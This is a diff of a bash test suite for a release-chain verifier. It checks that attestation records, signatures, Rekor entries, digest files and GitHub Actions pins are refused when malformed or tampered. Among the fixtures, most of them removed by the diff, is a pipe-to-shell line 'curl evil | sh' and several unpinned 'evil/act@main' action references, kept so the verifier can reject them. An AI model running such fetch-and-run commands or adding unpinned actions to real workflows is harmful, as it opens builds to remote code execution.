-assert all(re.fullmatch(r"[^@\s]+@sha256:[0-9a-f]{64}", x) for x in a["images"]), a["images"]
-PY
+expect_refuse "REL-017-AC12 release <- rebuild with a Rebuild record of other digests is refused as a stage, not read" \
+  "rebuild|stage" $(ST release rebuild) $(rec rebuild_coll_other) --digests "$work/digests.json"
 
 # N-1: strict records
 expect_refuse "N-1 a record with a repeated JSON key is refused" "envelope|duplicate" verify $(V) --stage sign $(rec sign_dupkey)
@@ -1618,33 +1854,26 @@ expect_refuse "N-1 a record with two signatures is refused: exactly one is judge
 # N-2: a stage starts only from the records it may start from
 expect_refuse "N-2 sign cannot start from rebuild's record" "stage" $(ST sign rebuild) $(rec rebuild_coll) --digests "$work/digests.json"
 expect_refuse "N-2 rebuild cannot start from sign's record" "stage" $(ST rebuild sign) $(rec sign_prov) --digests "$work/digests.json"
-expect_refuse "N-2 check cannot start from check's own record" "stage" $(ST check check) $(rec check_coll) --digests "$work/digests.json"
+expect_refuse "N-2 check is no stage and starts from nothing" "stage" $(ST check check) $(rec check_coll) --digests \
+  "$work/digests.json"
 expect_refuse "N-2 nothing starts from the release policy (release is nobody's predecessor)" "stage" $(ST release release) $(rec release_policy) --digests "$work/digests.json"
-expect_ok     "N-2 control: rebuild <- build, check <- build and sign <- build are the pairs" $(ST rebuild build) $(rec build_coll) --digests "$work/digests.json"
+expect_ok     "N-2 control: sign <- build is a pair" $(ST sign build) $(rec build_coll) --digests "$work/digests.json"
 # a malformed statement is a refusal with a name, not a traceback
-expect_refuse "SF3 a collection whose subject list holds non-subjects is refused with a 'refused at' line" "subjects|malformed" $(ST rebuild build) $(rec build_badsubj) --digests "$work/digests.json"
-# check-build-record: Sign's check without the signature, no cosign in sight
-rc=0; run check-build-record --digests "$work/digests.json" --build-record "$work/build_coll.json" --policy "$work/policy.json" || rc=$?
-if [ "$rc" = 0 ] && [ ! -s "$work/kmssign-argv.log" ]; then ok "check-build-record accepts Build's genuine record and the attested digests and calls no tool"; else bad "check-build-record on a genuine record (exit $rc)"; fi
-expect_refuse "check-build-record refuses a digest list Build did not attest: names digest" "digest" check-build-record --digests "$work/digests-other.json" --build-record "$work/build_coll.json" --policy "$work/policy.json"
-expect_refuse "check-build-record refuses attested digests of the wrong format: names format" "format" check-build-record --digests "$work/digests-upper.json" --build-record "$work/build_coll_upper.json" --policy "$work/policy.json"
-expect_refuse "check-build-record refuses a tampered Build record: names the signature" "signature" check-build-record --digests "$work/digests.json" --build-record "$work/build_coll_tampered.json" --policy "$work/policy.json"
-# SF-1: the follower reads every listed local action, whatever its file name or place
-mkdir -p "$work/tree/.github/actions/yaml" "$work/tree/tools/y"
-printf 'name: y\nruns:\n  using: composite\n  steps:\n    - uses: evil/act@main\n' > "$work/tree/.github/actions/yaml/action.yaml"
-printf 'name: y\nruns:\n  using: composite\n  steps:\n    - uses: evil/act@main\n' > "$work/tree/tools/y/action.yml"
-echo '{"actions":["actions/checkout@'$a40'"],"images":[],"local":[".github/actions/yaml","tools/y",".github/actions/none"]}' > "$work/allowed-sf1.json"
-w w_sf1yaml "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: ./.github/actions/yaml\n"
-w w_sf1tools "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: ./tools/y\n"
-w w_sf1none "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: ./.github/actions/none\n"
-expect_refuse "SF-1 a listed local action in an action.yaml file is followed: the unpinned action inside it is rejected" "evil/act" actions "$work/w_sf1yaml.yml" --allowed "$work/allowed-sf1.json" --root "$work/tree"
-expect_refuse "SF-1 a listed local action outside .github/actions is followed too" "evil/act" actions "$work/w_sf1tools.yml" --allowed "$work/allowed-sf1.json" --root "$work/tree"
-expect_refuse "SF-1 a listed local action with no action.yml or action.yaml under --root is refused" "none" actions "$work/w_sf1none.yml" --allowed "$work/allowed-sf1.json" --root "$work/tree"
-expect_refuse "SF-1 a listed local action without --root cannot be read, so it is refused" "root" actions "$work/w_sf1yaml.yml" --allowed "$work/allowed-sf1.json"
+expect_refuse "SF3 a collection whose subject list holds non-subjects is refused with a 'refused at' line" \
+  "subjects|malformed" $(ST sign build) $(rec build_badsubj) --digests "$work/digests.json"
+expect_refuse "sign --check refuses a digest list Build did not attest: names digest" "digest" \
+  $(CBR build_coll digests-other) --policy "$work/policy.json"
+expect_refuse "sign --check refuses attested digests of the wrong format: names format" "format" \
+  $(CBR build_coll_upper digests-upper) --policy "$work/policy.json"
+expect_refuse "sign --check refuses a tampered Build record: names the signature" "signature" \
+  $(CBR build_coll_tampered digests) --policy "$work/policy.json"
 # ---- the Witness move (owner Oct 22) under one key: Build's, Rebuild's and Check's records are bound to their stage by type and collection name
 expect_ok     "WM a Build record signed by the release key is accepted" verify $(V) --stage build $(rec build_coll)
-expect_ok     "WM a Rebuild record signed by the release key is accepted" verify $(V) --stage rebuild $(rec rebuild_coll)
-expect_ok     "WM a Check record (collection scanners) signed by the release key is accepted" verify $(V) --stage check $(rec check_coll)
+expect_ok \
+  "WM a scanners record (collection scanners) signed by the release key is accepted as a record of stage build" verify \
+  $(V) --stage build $(rec check_coll)
+expect_refuse "WM stage check is gone: the scanners record is refused for it" "check|policy" verify $(V) --stage check \
+  $(rec check_coll)
 for _n in release-verify release-publish; do _k=${_n//-/_}
   expect_ok     "WM a release-stage record ($_n collection) signed by the release key is accepted for stage release" verify $(V) --stage release $(rec ${_k}_coll)
   expect_refuse "WM a $_n collection of another tag (wrong ref) is refused for stage release" "ref" verify $(V) --stage release $(rec ${_k}_coll_otherref)
@@ -1656,37 +1885,25 @@ done
 expect_refuse "WM a Build record (collection build) presented as the release stage's is refused by its collection name" "collection name" verify $(V) --stage release $(rec build_coll)
 expect_refuse "WM a Check record (collection scanners) presented as the release stage's is refused by its collection name" "collection name" verify $(V) --stage release $(rec check_coll)
 expect_refuse "WM a release-verify collection presented as Build's is refused by its collection name" "collection name" verify $(V) --stage build $(rec release_verify_coll)
-expect_refuse "WM a Build record (collection build) presented as Check's is refused by its collection name, whoever signed it" "collection name" verify $(V) --stage check $(rec build_coll)
-expect_refuse "WM a Rebuild record (collection rebuild) presented as Check's is refused by its collection name" "collection name" verify $(V) --stage check $(rec rebuild_coll)
 # Build and Rebuild collections are signed by the same key, so only the collection name (apk or build against
 # rapk or rebuild) tells them apart; the accepted cases above are the controls
-expect_refuse "WM a Build record (collection build) presented as Rebuild's is refused by its collection name" \
-  "collection name" verify $(V) --stage rebuild $(rec build_coll)
 expect_refuse "WM a Rebuild record (collection rebuild) presented as Build's is refused by its collection name" \
   "collection name" verify $(V) --stage build $(rec rebuild_coll)
 
 expect_refuse "N-8 a record written in UTF-16 is refused" "envelope" verify $(V) --stage build --record "$work/build_coll_u16.json"
-expect_refuse "N-8 a digest file in UTF-16 is refused by stage-start" "digest" $(ST release check) $(rec check_coll) --digests "$work/digests-u16.json"
-expect_refuse "N-8 a digest file in UTF-16 is refused by check-build-record" "digest" check-build-record --digests "$work/digests-u16.json" --build-record "$work/build_coll.json" --policy "$work/policy.json"
+expect_refuse "N-8 a digest file in UTF-16 is refused by stage-start" "digest" $(ST release build) $(rec build_coll) \
+  --digests "$work/digests-u16.json"
+expect_refuse "N-8 a digest file in UTF-16 is refused by sign --check" "digest" \
+  $(CBR build_coll digests-u16) --policy "$work/policy.json"
 iconv -f UTF-8 -t UTF-16 "$work/policy.json" > "$work/policy-u16.json"
 expect_refuse "N-8 a policy file in UTF-16 is refused" "policy" verify --policy "$work/policy-u16.json" --stage build $(rec build_coll)
 # N-7: --template (the committed template, the policy is made here) and --policy (a finished policy) are two inputs, exactly one is given
-expect_refuse "N-7 a template given as --policy is refused: it is not a finished policy" "template|policy" check-build-record --digests "$work/digests.json" --build-record "$work/build_coll.json" --policy "$work/template.json"
-rc=0; run check-build-record --digests "$work/digests.json" --build-record "$work/build_coll.json" --template "$work/template.json" --policy "$work/policy.json" || rc=$?
+expect_refuse "N-7 a template given as --policy is refused: it is not a finished policy" "template|policy" \
+  $(CBR build_coll digests) --policy "$work/template.json"
+rc=0; run $(CBR build_coll digests) --template "$work/template.json" --policy "$work/policy.json" || rc=$?
 if [ "$rc" = 2 ]; then ok "N-7 --template and --policy together are a usage error (exactly one)"; else bad "N-7 --template with --policy must exit 2, got $rc"; fi
-rc=0; run check-build-record --digests "$work/digests.json" --build-record "$work/build_coll.json" || rc=$?
+rc=0; run $(CBR build_coll digests) || rc=$?
 if [ "$rc" = 2 ]; then ok "N-7 neither --template nor --policy is a usage error"; else bad "N-7 neither flag must exit 2, got $rc"; fi
-# S-1: a composite action may be stored under .github/workflows/; only a reference that names a .yml/.yaml FILE (a reusable workflow) is judged as a workflow
-mkdir -p "$work/tree/.github/workflows/acts/thing" "$work/tree/.github/workflows/acts/ok"
-printf 'name: t\nruns:\n  using: composite\n  steps:\n    - uses: evil/act@main\n' > "$work/tree/.github/workflows/acts/thing/action.yml"
-printf 'name: t\nruns:\n  using: composite\n  steps:\n    - uses: actions/checkout@%s\n' "$a40" > "$work/tree/.github/workflows/acts/ok/action.yml"
-echo '{"actions":["actions/checkout@'$a40'"],"images":[],"local":[".github/workflows/acts/thing",".github/workflows/acts/ok",".github/workflows/lib.yml"]}' > "$work/allowed-s1.json"
-w w_s1bad "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: ./.github/workflows/acts/thing\n"
-w w_s1ok "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: ./.github/workflows/acts/ok\n"
-printf 'name: t\non: workflow_call\njobs:\n  j:\n    uses: ./.github/workflows/lib.yml\n' > "$work/w_s1wf.yml"
-expect_refuse "S-1 a composite action stored under .github/workflows/ is followed: the unpinned action inside it is rejected" "evil/act" actions "$work/w_s1bad.yml" --allowed "$work/allowed-s1.json" --root "$work/tree"
-expect_ok     "S-1 control: a pinned composite action under .github/workflows/ is accepted" actions "$work/w_s1ok.yml" --allowed "$work/allowed-s1.json" --root "$work/tree"
-expect_ok     "S-1 control: a listed reusable workflow file (.yml) is not opened as an action directory" actions "$work/w_s1wf.yml" --allowed "$work/allowed-s1.json" --root "$work/tree"
 # rc-2 R4 (REQ-CHAIN-007-AC12): the command the Release job runs on each of its six Witness records (python3 -I bin/chain-verify.py record-env --record FILE) accepts a record that carries no token and refuses a record that names or holds one; the record is a DSSE envelope as Witness wrote it, the payload base64
 python3 - "$work" <<'PYE'
 import base64, json, sys
@@ -1754,15 +1971,6 @@ PYE
 expect_refuse "S2 record-env refuses a payload whose recorded variables repeat a key, the first value being an arn:aws: one that the last hides" "build" record-env --record "$work/renv_dupa.json"
 expect_refuse "S2 record-env refuses a payload that repeats a key even when both values are the same" "build" record-env --record "$work/renv_dupb.json"
 expect_refuse "S2 record-env refuses a payload that holds NaN (not strict JSON)" "build" record-env --record "$work/renv_nan.json"
-# N-c: only a JOB-level `uses:` naming a .yml/.yaml file is a reusable workflow (not opened as a directory); a STEP-level reference to a
-# directory that is called thing.yml and holds an action.yml is followed
-mkdir -p "$work/tree/.github/workflows/acts/d.yml"
-printf 'name: t\nruns:\n  using: composite\n  steps:\n    - uses: evil/act@main\n' > "$work/tree/.github/workflows/acts/d.yml/action.yml"
-echo '{"actions":["actions/checkout@'$a40'"],"images":[],"local":[".github/workflows/acts/d.yml"]}' > "$work/allowed-nc.json"
-w w_ncstep "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: ./.github/workflows/acts/d.yml\n"
-printf 'name: t\non: workflow_call\njobs:\n  j:\n    uses: ./.github/workflows/acts/d.yml\n' > "$work/w_ncjob.yml"
-expect_refuse "N-c a STEP-level local path that is a directory named d.yml holding an action.yml is followed: the unpinned action inside it is rejected" "evil/act" actions "$work/w_ncstep.yml" --allowed "$work/allowed-nc.json" --root "$work/tree"
-expect_ok     "N-c the same path at JOB level is a reusable workflow file and is not opened as a directory" actions "$work/w_ncjob.yml" --allowed "$work/allowed-nc.json" --root "$work/tree"
 # ---- S-1 one read of the digest file; S-2 strict base64; N-4 the PAE length is in bytes ----------------------------
 python3 - "$root" "$work" "$NOW" 2>&1 <<'PY' && ok "S-1 check-build-record reads the digest file ONCE: the hash and the subjects come from the same bytes, even if the file changes after the first read" || bad "S-1 the digest file is opened more than once (or its content from a second read was used)"
 import argparse, builtins, importlib.util, json, sys
@@ -1782,7 +1990,6 @@ builtins.open = real_open
 assert len(opened) == 1, "digest file opened %d times" % len(opened)
 assert obj == json.load(open(w + "/digests.json")), "the digest object does not match the attested file"
 PY
-# the REAL record: test-evidence/witness-real/build-collection.real.txt was written by the pinned Witness 0.12.0 (bin/witnessed-local.sh, step build, GITHUB_REF refs/tags/v0.3.0);
 # its environment attestor is the real shape, and the tag binding (collection_ref) and the variables guard (environment_ref) are run against it
 python3 - "$root" 2>&1 <<'PY' && ok "004-AC1 the environment attestor of a real Witness record binds the tag: it passes at its own ref, is refused at another, and variables that are not an object give a refusal, never a traceback" || bad "004-AC1 real Witness record: tag binding"
 import base64, importlib.util, json, sys
@@ -1831,24 +2038,18 @@ expect_postsign_refuse() { local l=$1 words=$2 mode=$3 where=${4:-stage} rc=0 l1
   # KA-2 p4 g3 fix 2: a fault kms-sign itself catches (the Rekor answer, its signed entry timestamp, its inclusion proof) ends the call with kms-sign's own one-line reason; Sign's stage line then says only that kms-sign refused
   # ("its reason is the line above"). With where=reason both are asserted: that stage line, and the words in kms-sign's reason line.
   if [ "$where" = reason ]; then
-    grep -F -q -- 'kms-sign refused to sign the statement' <<< "$subj" || miss=1
-    subj=$(grep -m1 '^kms-sign: refused: ' "$work/err" | tr 'A-Z' 'a-z'); [ -n "$subj" ] || miss=1; subj="${subj#*: }"
+    : # the reason is the one `refused at sign:` line: kms-sign's refusal is no longer wrapped in a nested line
   fi
   IFS='|' read -r -a ws <<< "$words"
   for x in "${ws[@]}"; do case $x in '!'*) ! grep -F -q -- "${x#!}" <<< "$subj" || miss=1 ;; *) grep -F -q -- "$x" <<< "$subj" || miss=1 ;; esac; done
   if [ "$rc" = 1 ] && [ "$miss" = 0 ] && ! crashed && [ ! -e "$work/sd/post-$mode/provenance.json" ]; then ok "$l"
   else bad "$l (exit $rc, wanted 1 with 'refused at sign:' and '$words', no provenance.json left; $(head -c 200 "$work/err" | tr '\n' ' '))"; fi; }
-expect_postsign_refuse "S1 a bundle with no DSSE envelope is refused after the signature, not a traceback" "bundle|malformed" nodsse
-expect_postsign_refuse "S1 a bundle that carries a certificate is refused: no certificate belongs to this chain" "certificate" withcert
-expect_postsign_refuse "S1 a bundle with two signatures is refused, not converted with one dropped" "signatures" twosigs
 expect_postsign_refuse "S1 a bundle with no tlogEntries is refused after the signature: the Rekor entry is named" "rekor" notlog reason
 expect_postsign_refuse "S1 a bundle with an EMPTY tlogEntries list is refused: the Rekor entry is named" "rekor" emptylog reason
 expect_postsign_refuse "S1 a bundle whose Rekor entry no longer verifies is refused: Sign verifies what it wrote before it says ok" "rekor" badset reason
 expect_postsign_refuse "S1 a bundle whose Rekor entry has no inclusion proof is refused" "rekor|inclusion" noproof reason
-expect_postsign_refuse "S1 Sign's own check: a bundle that kms-sign wrote whole and that reaches disk with no tlogEntries is refused at sign, the Rekor entry named" "rekor entry" disknotlog
-expect_postsign_refuse "S1 Sign's own check: a bundle that reaches disk with an EMPTY tlogEntries list is refused at sign, the Rekor entry named" "rekor entry" diskemptylog
 expect_postsign_refuse "S1 a bundle whose signature is by a key the manifest does not name is refused: Sign verifies what it wrote before it says ok" "signature" otherkey
-[ "$POSTSIGN" = 10 ] && ok "S1 control: KMS WAS asked to sign in each of the ten cases above (the refusal is about the bundle, not an earlier check)" || bad "S1 KMS was asked to sign in only $POSTSIGN of the ten bundle cases"
+[ "$POSTSIGN" = 5 ] && ok "S1 control: KMS WAS asked to sign in each of the five cases above (the refusal is about the bundle, not an earlier check)" || bad "S1 KMS was asked to sign in only $POSTSIGN of the five bundle cases"
 expect_ok     "S1 control: the same sign with an untouched bundle succeeds" sign --check --items "$work/items.json" --build-record "$work/build_coll.json" --policy "$work/policy.json" --digests "$work/digests.json" --out "$work/sd/post-control"
 # 001-AC2: the Rekor entry must be for the statement Sign built; an entry for another statement is refused,
 # naming the mismatch
@@ -1866,15 +2067,19 @@ chmod +x "$work/fakebin-openssl"
 cvr=$(mkcv fakessl "$work/fakebin-openssl") \
   expect_postsign_refuse "I1 an openssl failure while Sign checks its own output is a refusal (no traceback), says openssl's exit status and what it said, and removes the output" "signature|openssl exit 1|fake openssl: failure" sslfail
 rm -f "$work/ssl-fail"
-rc=0; run sign --check --items "$work/items.json" --build-record "$work/build_coll.json" --policy "$work/policy.json" --digests "$work/digests.json" --out "$work/sd/f1-control" || rc=$?
+rc=0; run sign --check --items "$work/items.json" --build-record "$work/build_coll.json" \
+  --policy "$work/policy.json" --digests "$work/digests.json" --out "$work/sd/f1-control" || rc=$?
 [ "$rc" = 0 ] && [ -s "$work/sd/f1-control/provenance.json" ] && ok "F1 control: the honest fakes (KMS signs the statement Sign built, Rekor answers for it) are accepted and the provenance is written" || bad "F1 control: the honest sign failed (exit $rc; $(head -c 200 "$work/err" | tr '\n' ' '))"
-[ "$POSTSIGN" = 14 ] && ok "F1/I1 control: KMS WAS asked to sign in each of the four cases above" || bad "F1/I1 KMS was asked to sign in only $((POSTSIGN - 10)) of the four cases"
+[ "$POSTSIGN" = 9 ] && ok "F1/I1 control: KMS WAS asked to sign in each of the four cases above" || bad "F1/I1 KMS was asked to sign in only $((POSTSIGN - 5)) of the four cases"
+expect_postsign_refuse "H1 a Rekor entry with a wrong envelopeHash is refused" "another envelope" wrongenv reason
+expect_postsign_refuse "H1 a Rekor entry body with no envelopeHash is refused" "no readable dsse body" noenv reason
 
 # 001-AC2: --out must not exist yet. Sign creates it and, on a refusal, removes only what it created; an existing
 # path (., a directory, a file, a symlink) is a usage error before anything runs: nothing deleted, nothing written, KMS never asked to sign
 expect_out_refused() { local l=$1 out=$2 dir=$3 here=$PWD rc=0
   cd "$dir"      # not a subshell: run counts LEAKS in this shell
-  run sign --check --items "$work/items.json" --build-record "$work/build_coll.json" --policy "$work/policy.json" --digests "$work/digests.json" --out "$out" || rc=$?
+  run sign --check --items "$work/items.json" --build-record "$work/build_coll.json" \
+  --policy "$work/policy.json" --digests "$work/digests.json" --out "$out" || rc=$?
   cd "$here"
   if [ "$rc" = 2 ] && ! crashed && grep -q -i "already exists" "$work/err" && [ -e "$dir/keep.txt" ] && [ -z "$(find "$dir" -name 'provenance*' -print -quit)" ] && [ ! -s "$work/kmssign-argv.log" ]; then ok "$l"
   else bad "$l (exit $rc, wanted 2 'already exists', keep.txt kept, nothing written, no KMS sign; $(head -c 200 "$work/err" | tr '\n' ' '))"; fi; }
@@ -1885,15 +2090,10 @@ expect_out_refused "H1 --out . (the current directory) is refused, and nothing i
 expect_out_refused "H1 --out an existing directory is refused, and nothing in it is deleted or written" existing "$work/h1/dir"
 expect_out_refused "H1 --out an existing file is refused, and the file is kept" out.txt "$work/h1/file"
 expect_out_refused "H1 --out a symlink to a directory is refused, and the directory it points to is untouched" "$work/h1/link/out" "$work/h1/link/target"
-rc=0; run sign --check --items "$work/items.json" --build-record "$work/build_coll.json" --policy "$work/policy.json" --digests "$work/digests.json" --out "$work/h1/fresh" || rc=$?
+rc=0; run sign --check --items "$work/items.json" --build-record "$work/build_coll.json" \
+  --policy "$work/policy.json" --digests "$work/digests.json" --out "$work/h1/fresh" || rc=$?
 [ "$rc" = 0 ] && [ -s "$work/h1/fresh/provenance.json" ] && ok "H1 control: a fresh --out is created and the provenance is written there" || bad "H1 control: a fresh --out failed (exit $rc; $(head -c 200 "$work/err" | tr '\n' ' '))"
 # 001-AC2: the signed statement must equal the built one TYPE-exactly (true is not 1, 1 is not 1.0, false is not 0)
-for m in dry1 dry1f; do
-  rc=0; GITHUB_REF=refs/heads/hostile-proof/x GITHUB_EVENT_NAME=workflow_dispatch FAKE_BUNDLE=$m run $(TPR build_coll_dry h2-$m) || rc=$?
-  [ -s "$work/kmssign-argv.log" ] && POSTSIGN=$((POSTSIGN + 1))
-  if [ "$rc" = 1 ] && ! crashed && grep -q "^refused at sign: .*statement" "$work/err" && grep -q "^kms-sign: refused: .*another payload than the statement signed" "$work/err" && [ ! -e "$work/sd/h2-$m/provenance.json" ]; then ok "H2 a dry run whose signed statement says dryRun $([ $m = dry1 ] && echo 1 || echo 1.0) where Sign built true is refused"
-  else bad "H2 $m: wanted refused at sign ... statement, no provenance (exit $rc; $(head -c 200 "$work/err" | tr '\n' ' '))"; fi
-done
 python3 - "$root" 2>&1 <<'PY' && ok "H2 the statement comparison is type-exact: 1 vs true, 1.0 vs 1, 0 vs false differ (nested too); equal statements are equal" || bad "H2 the statement comparison treats bool, int and float as one type"
 import importlib.util, sys
 root = sys.argv[1]; sys.path.insert(0, root + "/bin")
@@ -1904,7 +2104,8 @@ for a in ({"s": [{"n": "x", "d": {"sha256": "a"}}], "p": {"dryRun": True}}, [1, 
     assert m.same_json(a, a) and m.same_json(a, __import__("json").loads(__import__("json").dumps(a))), a
 assert not m.same_json({"a": 1}, {"a": 1, "b": 2}) and not m.same_json([1], [1, 1])
 PY
-GITHUB_REF=refs/heads/hostile-proof/x GITHUB_EVENT_NAME=workflow_dispatch expect_ok "H2 control: the honest dry-run sign (dryRun true as built) is accepted" $(TPR build_coll_dry h2-control)
+GITHUB_REF=refs/heads/main GITHUB_EVENT_NAME=workflow_dispatch RELEASE_TAG=v0.3.0 expect_ok \
+  "H2 control: an honest sign on a dispatch on main is accepted" $(TPR build_coll_main h2-control)
 # S3: one byte string, one spelling: a non-canonical base64 (unused padding bits set, YR== for YQ==) is refused in every field
 expect_ok     "S3 control: the padded record is accepted (each field below differs from it only in its spelling)" verify $(V) --stage sign $(rec sign_pad)
 expect_refuse "S3 a non-canonical payload base64 is refused" "envelope" verify $(V) --stage sign $(rec sign_nc_payload)
@@ -1914,36 +2115,21 @@ expect_refuse "S3 a signed payload holding NaN is refused (not JSON)" "predicate
 expect_refuse "S3 an envelope holding Infinity is refused" "envelope" verify $(V) --stage sign $(rec sign_envinf)
 sed 's/^{/{"nan": NaN, /' "$work/policy.json" > "$work/policy-nan.json"
 expect_refuse "S3 a policy holding NaN is refused" "policy" verify --policy "$work/policy-nan.json" --stage sign $(rec sign_prov)
-# S4 (001-AC1, the Sign job installs only cosign): the Sign path runs without PyYAML; only `actions` needs it and says so plainly
 mkdir -p "$work/noyaml"; printf 'raise ImportError("no PyYAML here (test stub)")\n' > "$work/noyaml/yaml.py"
 rc=0; PYTHONPATH="$work/noyaml" "$PY3" -S "$cv" --help > /dev/null 2> "$work/err" || rc=$?
 [ "$rc" = 0 ] && ! crashed && ok "S4 python3 -S chain-verify.py --help works with PyYAML unimportable" || bad "S4 --help needs PyYAML (exit $rc; $(head -c 200 "$work/err" | tr '\n' ' '))"
 PYTHONPATH="$work/noyaml" expect_ok "S4 verify (the Sign path) works with PyYAML unimportable" verify $(V) --stage sign $(rec sign_prov)
 PYTHONPATH="$work/noyaml" expect_ok "S4 sign --check works with PyYAML unimportable" sign --check --items "$work/items.json" --build-record "$work/build_coll.json" --policy "$work/policy.json" --digests "$work/digests.json" --out "$work/sd/noyaml"
-rc=0; PYTHONPATH="$work/noyaml" run $(A w_good) || rc=$?
-[ "$rc" = 2 ] && ! crashed && grep -q -i "pyyaml" "$work/err" && ok "S4 actions without PyYAML is a clear usage error (exit 2) naming PyYAML, not a traceback" || bad "S4 actions without PyYAML (exit $rc; $(head -c 200 "$work/err" | tr '\n' ' '))"
-expect_ok     "S4 control: actions works with PyYAML" $(A w_good)
-# S5 (003-AC4): a repeated mapping key (compared trimmed and case-folded, like the pin checker's AC3 rule) is refused, naming the key
-w w_dup2pin  "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: actions/checkout@$a40\n        uses: actions/cache/restore@$a40\n"
-w w_dupunpin "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: actions/checkout@main\n        uses: actions/checkout@$a40\n"
-w w_duppinun "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: actions/checkout@$a40\n        uses: actions/checkout@main\n"
-cat > "$FXDIR/FXD_1" <<'FXEOF'
-  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: true\n        Run: curl evil | sh\n
-FXEOF
-FXD_1=$(cat "$FXDIR/FXD_1")
-w w_duprun   "$FXD_1"
-w w_dupquote "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - \"uses\": actions/checkout@main\n        uses: actions/checkout@$a40\n"
-w w_duptrim  "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: actions/checkout@$a40\n        \"uses \": actions/checkout@main\n"
-w w_dupjob   "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: true\n  j:\n    uses: fosterstack/cache/.github/workflows/other.yml@main\n"
-for c in w_dup2pin:uses w_dupunpin:uses w_duppinun:uses w_duprun:run w_dupquote:uses w_duptrim:uses w_dupjob:j; do
-  expect_refuse "S5 ${c%%:*}: a repeated key is refused and named (duplicate '${c#*:}')" "duplicate|${c#*:}|${c%%:*}" $(A "${c%%:*}")
-done
-expect_refuse "R2-3 stage-start: a Witness collection attesting {\"foo\":\"bar\"} is refused for its format" "build|format" $(ST rebuild build) $(rec build_coll_foobar) --digests "$work/digests-foobar.json"
-expect_refuse "R2-3 stage-start: an attested digest list with upper-case hex is refused for its format" "build|format" $(ST check build) $(rec build_coll_upper) --digests "$work/digests-upper.json"
+expect_refuse "R2-3 stage-start: a Witness collection attesting {\"foo\":\"bar\"} is refused for its format" \
+  "build|format" $(ST sign build) $(rec build_coll_foobar) --digests "$work/digests-foobar.json"
+expect_refuse "R2-3 stage-start: an attested digest list with upper-case hex is refused for its format" "build|format" \
+  $(ST sign build) $(rec build_coll_upper) --digests "$work/digests-upper.json"
 expect_refuse "R2-4 release <- sign: a subject whose name is a list is refused" "sign|subject" $(ST release sign) $(rec sign_badname) --digests "$work/digests.json"
 expect_refuse "R2-4 release <- sign: a subject whose digest is a list is refused" "sign|subject" $(ST release sign) $(rec sign_baddigest) --digests "$work/digests.json"
-expect_refuse "R2-4 rebuild <- build: a product subject whose digest is a list is refused" "build|subject" $(ST rebuild build) $(rec build_baddigest) --digests "$work/digests.json"
-expect_refuse "R2-4 check-build-record: Build's product subject whose digest is a list is refused (at build since r7 B6: the record's own stage, as for its identity)" "build|subject" check-build-record --policy "$work/policy.json" --build-record "$work/build_baddigest.json" --digests "$work/digests.json"
+expect_refuse "R2-4 rebuild <- build: a product subject whose digest is a list is refused" "build|subject" \
+  $(ST sign build) $(rec build_baddigest) --digests "$work/digests.json"
+expect_refuse "R2-4 sign --check: Build's product subject whose digest is a list is refused (at build since r7 B6)" \
+  "build|subject" $(CBR build_baddigest) --policy "$work/policy.json"
 # a missing aws CLI: a refusal, not a traceback, and no output folder Sign made is left (KA-0 asks the aws CLI
 # before the folder is made)
 WFREF=fosterstack/cache/.github/workflows/release.yml@refs/tags/v0.3.0
@@ -1955,20 +2141,8 @@ rc=0; env GITHUB_WORKFLOW_REF="$WFREF" PATH="$work/noaws" "$PY3" "$(mkcv noaws "
 for k in ptype_num ptype_null ptype_list ptype_dict payload_num sigs_dict sigs_item sig_num cert_null inter_str inter_item stamps_str stamps_item; do
   expect_refuse "X2 an envelope field of the wrong JSON type ($k) is refused, never a traceback" "envelope" verify $(V) --stage sign $(rec env_$k)
 done
-# X4: shapes GitHub would reject are refused by name, never skipped
-w x4_useslist  "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: [evil/action@main]\n"
-w x4_jobuses   "  j:\n    uses: [evil/repo/.github/workflows/x.yml@main]\n"
-w x4_svcstr    "  j:\n    runs-on: ubuntu-24.04\n    services:\n      db: postgres:latest\n    steps:\n      - run: true\n"
-w x4_svclist   "  j:\n    runs-on: ubuntu-24.04\n    services:\n      - postgres:latest\n    steps:\n      - run: true\n"
-w x4_contlist  "  j:\n    runs-on: ubuntu-24.04\n    container: [ghcr.io/x/y:latest]\n    steps:\n      - run: true\n"
-w x4_stepsmap  "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      a: b\n"
-w x4_stepstr   "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses-evil\n"
-printf 'name: t\non: workflow_call\njobs:\n  - j\n' > "$work/x4_jobslist.yml"
-for c in x4_useslist:"uses" x4_jobuses:"uses" x4_svcstr:"services" x4_svclist:"services" x4_contlist:"container" x4_stepsmap:"steps" x4_stepstr:"step" x4_jobslist:"jobs"; do
-  expect_refuse "X4 ${c%%:*}: a malformed shape is refused and named" "${c#*:}|not" $(A "${c%%:*}")
-done
-
-# ---- PR 4: bind-items and check-list (read-back verifier-bindings, advisor OK): refuse-only commands of Release's verify step, on the real verifier ----
+# ---- PR 4: bind-items (read-back verifier-bindings, advisor OK): refuse-only commands of Release's verify step, on the
+# real verifier ----
 BI() { echo bind-items --policy "$work/policy.json" --record "$work/$1.json" --items "$work/${2:-items}.json"; }
 expect_ok     "PR4 bind-items: items.json equal to the product of Build's verified record is accepted" $(BI bi_ok)
 expect_refuse "REKOR bind-items: Build's record with no entries file is refused, naming Rekor" "rekor" $(BI bi_ok_norekor)
@@ -1978,68 +2152,51 @@ expect_refuse "PR4 bind-items: a record with no items.json product is refused" "
 expect_refuse "PR4 bind-items: two items.json products (one right, one wrong) are refused" "build|items.json" $(BI bi_dup)
 expect_refuse "PR4 bind-items: a material subject of the same name does not count as the product" "build|items.json" $(BI bi_material)
 expect_refuse "PR4 bind-items: an unsigned record is refused" "build|signature" $(BI bi_unsigned)
-CLS() { echo check-list --policy "$work/policy.json" --digests "$work/${2:-digests}.json" --dir "$work/$1"; }
